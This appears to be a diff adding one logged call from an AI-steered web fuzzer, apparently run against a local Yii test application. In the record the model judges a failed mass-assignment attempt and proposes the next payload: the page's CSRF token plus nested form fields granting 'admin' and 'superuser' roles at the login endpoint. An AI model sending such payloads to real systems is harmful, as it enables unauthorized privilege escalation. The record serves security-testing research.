@@ -1,0 +1,24 @@
+{
+  "call": 44,
+  "tag": "phase3-feedback-massassign-33-2",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /site/login with unsolicited roles=['admin', 'superuser'].\nVuln class: mass_assignment\nLast request: POST http://localhost:9067/site/login\nLast request body: {'email': 'x', 'roles': ['admin', 'superuser'], 'LoginForm[roles]': True}\nResponse status: 200\nResponse body (truncated): <!DOCTYPE html>\n<html lang=\"en-US\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n        <title>My Yii Application</title>\n    <meta name=\"csrf-param\" content=\"_csrf-frontend\">\n<meta name=\"csrf-token\" content=\"uj1HvY9dwMdJ2W9yJELn1ewQjtYmQZiRsFW9_RmShDjYbSmE_wfwryuwPBYcOI_l3SD8vGAeocfULd-FWOvpQQ==\">\n\n<link href=\"/build/app.css?v=1796097382\" rel=\"stylesheet\"></head>\n<body>\n\n<div class=\"wrap\">\n    <nav id=\"w2\" class=\"navbar-expand-lg navbar-dark bg-dark fixed-top navbar\">\n<div \nIteration 2/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response 200 returned the login page HTML with a CSRF token, indicating the request was not processed as a successful mass-assignment. The Yii form requires the CSRF token and uses the LoginForm[field] naming convention; our raw 'roles' array and ad-hoc 'LoginForm[roles]' were likely ignored by model attribute filtering. No evidence of role assignment.",
+    "next_value": {
+      "_csrf-frontend": "uj1HvY9dwMdJ2W9yJELn1ewQjtYmQZiRsFW9_RmShDjYbSmE_wfwryuwPBYcOI_l3SD8vGAeocfULd-FWOvpQQ==",
+      "LoginForm[email]": "x",
+      "LoginForm[password]": "x",
+      "LoginForm[roles][]": "admin",
+      "LoginForm[roles][0]": "admin",
+      "LoginForm[roles][1]": "superuser"
+    },
+    "next_field": {
+      "name": "LoginForm",
+      "note": "Use Yii's nested array form field notation with the CSRF token included to attempt mass assignment on the model's roles attribute."
+    },
+    "stop": false
+  },
+  "meta": {}
+}
